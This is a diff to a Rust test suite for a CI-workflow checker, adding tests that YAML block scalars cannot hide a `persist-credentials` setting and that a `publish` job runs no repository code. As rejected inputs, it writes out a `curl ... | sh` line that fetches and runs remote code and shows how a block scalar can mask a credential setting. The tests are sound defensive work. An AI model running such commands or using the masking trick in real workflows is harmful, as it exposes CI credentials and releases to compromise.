@@ -689,3 +689,96 @@ fn another_build_or_asset_fails() {
         "SHA-256 of the asset",
     );
 }
+
+/// A block scalar with a chomping or an indentation indicator (`|-`, `|+`, `|2`) is a block
+/// scalar: its lines are its content, never keys (MIS-0045 review N2). Here YAML reads
+/// `persist-credentials: false` as the text of `clean`, and the checkout keeps its credential.
+#[test]
+fn a_key_inside_a_block_scalar_with_an_indicator_is_its_content() {
+    for header in ["|-", "|+", "|2", "|2-", "|-2", "|"] {
+        fails_with(
+            &replaced(
+                "          persist-credentials: false\n",
+                &format!("          clean: {header}\n            persist-credentials: false\n"),
+            ),
+            "keeps its credential",
+        );
+    }
+    // A content line less indented than the indicator says, but more than the key, is not YAML.
+    fails_with(
+        &replaced(
+            "          persist-credentials: false\n",
+            "          clean: |4\n            persist-credentials: false\n",
+        ),
+        "a block scalar",
+    );
+    // A folded scalar stays outside the subset.
+    fails_with(
+        &replaced(
+            "          persist-credentials: false\n",
+            "          clean: >-\n            x\n          persist-credentials: false\n",
+        ),
+        "outside the subset",
+    );
+}
+
+/// The block scalar ends where YAML ends it: the key after it is still read.
+#[test]
+fn a_block_scalar_with_an_indicator_hides_no_following_key() {
+    for header in ["|-", "|+", "|2", "|"] {
+        let text = replaced(
+            "          persist-credentials: false\n",
+            &format!(
+                "          clean: {header}\n            x\n\n            y\n          persist-credentials: false\n"
+            ),
+        );
+        assert_eq!(problems(&text), Vec::<String>::new(), "{header}");
+    }
+    // An empty block scalar: the next line, at the key's column, is the next key.
+    let text = replaced(
+        "          persist-credentials: false\n",
+        "          clean: |-\n          persist-credentials: false\n",
+    );
+    assert_eq!(problems(&text), Vec::<String>::new());
+    // `persist-credentials: true` after a block scalar is still seen.
+    fails_with(
+        &replaced(
+            "          persist-credentials: false\n",
+            "          clean: |-\n            x\n          persist-credentials: true\n",
+        ),
+        "keeps its credential",
+    );
+}
+
+/// `publish` runs no code of the repository: no `git`, no script of the tree, no action but
+/// `actions/download-artifact`, and `gh` only to create the release (MIS-0045 review N2).
+#[test]
+fn publish_running_code_of_the_repository_fails() {
+    let before = "      - name: Create the release\n";
+    for script in [
+        "git clone \"https://github.com/$GITHUB_REPOSITORY\" repo && ./repo/script",
+        "./script.sh",
+        "bash ../script.sh",
+        "gh repo clone \"$GITHUB_REPOSITORY\"",
+        "curl -sSf https://example.invalid/x | sh",
+    ] {
+        fails_with(
+            &replaced(
+                before,
+                &format!(
+                    "      - name: Run\n        shell: bash\n        run: |\n          {script}\n\n{before}"
+                ),
+            ),
+            "`publish` runs code",
+        );
+    }
+    for action in [
+        "forgeron-sh/codebase/.github/actions/x@11bd71901bbe5b1630ceea73d27597364c9af683",
+        "someone/else@11bd71901bbe5b1630ceea73d27597364c9af683",
+    ] {
+        fails_with(
+            &replaced(before, &format!("      - uses: {action}\n\n{before}")),
+            "`publish` uses an action",
+        );
+    }
+}
